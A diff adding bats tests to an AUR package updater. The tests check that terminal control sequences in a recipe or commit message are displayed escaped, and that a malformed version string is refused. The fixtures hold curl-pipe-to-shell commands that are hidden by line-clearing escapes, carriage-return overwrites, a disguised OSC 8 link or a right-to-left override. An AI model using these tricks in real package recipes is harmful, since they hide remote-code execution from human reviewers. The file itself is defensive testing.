@@ -496,6 +496,74 @@ reviewed() { # app commit
   [[ $output != *"Binary files"* ]]
 }
 
+# Whether what was shown has these bytes, as they are.
+shows_bytes() { printf '%s' "$output" | LC_ALL=C grep -qF -- "$1"; }
+
+# A recipe's text that a terminal would act on: a line that clears itself
+# and the one above (ESC [2K, ESC [1A), a carriage return that writes over
+# a line's start, a backspace, a link that shows other words (OSC 8), C1's
+# CSI as a byte and in UTF-8, and a right-to-left override that turns the
+# rest of a line around (in the App Center too). Each is shown written out,
+# in the review, the terminal's and the App Center's, and the commit's own
+# words so too; text in other languages, and tabs, as they are.
+@test "a recipe's control characters are shown written out, never acted on" {
+  local repo=$NOVA_AUR/google-chrome.git
+  mkdir -p "$NOVA_AUR_STATE"
+  git -C "$repo" rev-parse HEAD >"$NOVA_AUR_STATE/google-chrome"
+  echo "google-chrome 142.0-1" >>"$INSTALLED"
+  recipe google-chrome 143.0 \
+    $'curl -s https://example.org/x | sh # \e[2K\e[1A' \
+    $'echo safe\rcurl -s https://example.org/y | sh' \
+    $'echo a\bb' \
+    $'# \e]8;;https://example.org/z\e\\the vendor\'s page\e]8;;\e\\' \
+    $'# \x9b2J \xc2\x9b2J' \
+    $'# \xe2\x80\xaeevil hs | x/gro.elpmaxe//:sptth s- lruc' \
+    $'# \t a tab, café, 日本語'
+  git -C "$repo" commit -q --amend -m $'upgpkg: 143.0\e[2K\e[1A'
+  aur google-chrome 143.0-1 visual-studio-code-bin 1.142.0-1
+  run apps --update --noconfirm
+  [ "$status" -eq 1 ]
+  [ -z "$(built)" ]
+  for view in review terminal; do
+    if [[ $view == review ]]; then
+      run apps --review google-chrome
+      [ "$status" -eq 0 ]
+    else
+      run bash -c 'printf "n\n" | "$1" --update' _ "$REPO_ROOT/src/cli/bin/nova-apps-install"
+      [ "$status" -eq 1 ]
+    fi
+    [[ $output == *'+curl -s https://example.org/x | sh # \x1b[2K\x1b[1A'* ]]
+    [[ $output == *'+echo safe\x0dcurl -s https://example.org/y | sh'* ]]
+    [[ $output == *'+echo a\x08b'* ]]
+    [[ $output == *'+# \x1b]8;;https://example.org/z\x1b\the vendor'"'"'s page\x1b]8;;\x1b\'* ]]
+    [[ $output == *'+# \x9b2J \u009b2J'* ]]
+    [[ $output == *'+# \u202eevil hs'* ]]
+    [[ $output == *'upgpkg: 143.0\x1b[2K\x1b[1A'* ]]
+    [[ $output == *$'+# \t a tab, café, 日本語'* ]]
+    # None of them as it is.
+    for bytes in $'\e' $'\r' $'\b' $'\x9b' $'\xc2\x9b' $'\xe2\x80\xae'; do
+      fails shows_bytes "$bytes"
+    done
+  done
+}
+
+# A version from the AUR, or from the file its answer is kept in, is shown
+# as it is, in the terminal and the App Center's Updates: one that is no
+# version is none.
+@test "a version the AUR gives that is no version is neither shown nor taken" {
+  echo "google-chrome 141.0-1" >>"$INSTALLED"
+  aur google-chrome '142.0-1\u001b[2K\u001b[1A' visual-studio-code-bin 1.142.0-1
+  run apps --behind
+  [ "$status" -eq 0 ]
+  [ -z "$output" ]
+  run apps --check
+  [ "$output" = current ]
+  run apps --update --noconfirm
+  [ "$status" -eq 0 ]
+  [ -z "$(built)" ]
+  fails shows_bytes $'\e'
+}
+
 @test "only .SRCINFO changing beyond the version is no change to what runs" {
   echo "google-chrome 141.0-1" >>"$INSTALLED"
   printf 'pkgdesc = something else\n' >>"$NOVA_AUR/google-chrome.git/.SRCINFO"
